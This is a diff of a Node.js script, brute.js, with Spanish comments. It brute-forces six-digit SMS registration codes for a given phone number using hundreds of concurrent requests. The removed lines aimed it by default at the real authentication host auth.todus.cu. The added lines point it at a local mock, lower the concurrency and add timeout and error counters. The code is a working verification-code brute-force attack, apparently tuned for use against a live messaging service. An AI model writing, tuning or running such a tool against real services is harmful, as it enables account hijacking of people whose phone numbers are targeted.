@@ -1,11 +1,18 @@
-// brute.js — solo register, sin reserve, contra un número, en local.
-// Uso: node brute.js [number] [target]
-// Env: CONC (default 200), START (0), END (999999)
+// brute.js — solo register, sin reserve, contra un número.
+// Uso local:   node brute.js [number] [target]
+// Uso Render:  TARGET=http://todus-mock:8080 node brute.js
+//
+// Env:
+//   TARGET  URL del mock (default http://127.0.0.1:8080)
+//   NUMBER  número (default 5350321300)
+//   CONC    concurrencia (default 250)
+//   START   código inicial (default 0)
+//   END     código final inclusive (default 999999)
 
-const NUMBER = process.argv[2] || "5350321300";
-const TARGET = process.argv[3] || "https://auth.todus.cu";
+const TARGET = process.argv[3] || process.env.TARGET || "http://127.0.0.1:8080";
+const NUMBER = process.argv[2] || process.env.NUMBER || "5350321300";
 
-const CONC  = parseInt(process.env.CONC  || "1000", 10);
+const CONC  = parseInt(process.env.CONC  || "250", 10);
 const START = parseInt(process.env.START || "0", 10);
 const END   = parseInt(process.env.END   || "999999", 10);
 
@@ -104,6 +111,7 @@ async function tryRegister(code) {
 
   const t0 = Date.now();
   let done = 0, failed = 0, hit = null;
+  let timeouts = 0, netErrors = 0;
   const inFlight = new Set();
 
   for (let i = START; i <= END && !hit; i++) {
@@ -129,6 +137,11 @@ async function tryRegister(code) {
       })
       .catch((e) => {
         failed++;
+        if (/timeout|abort/i.test(e.message) || e.name === "AbortError") {
+          timeouts++;
+        } else {
+          netErrors++;
+        }
         if (failed <= 10) console.log(`error code=${code}: ${e.message}`);
       });
 
@@ -143,6 +156,8 @@ async function tryRegister(code) {
   console.log("=== RESUMEN ===");
   console.log(`Intentos:   ${done}`);
   console.log(`Fallidos:   ${failed}`);
+  console.log(`Timeouts:   ${timeouts}`);
+  console.log(`Net errors: ${netErrors}`);
   console.log(`Tiempo:     ${dt.toFixed(2)}s`);
   console.log(`Throughput: ${(done / dt).toFixed(0)} req/s`);
   console.log(`HIT:        ${hit || "ninguno"}`);
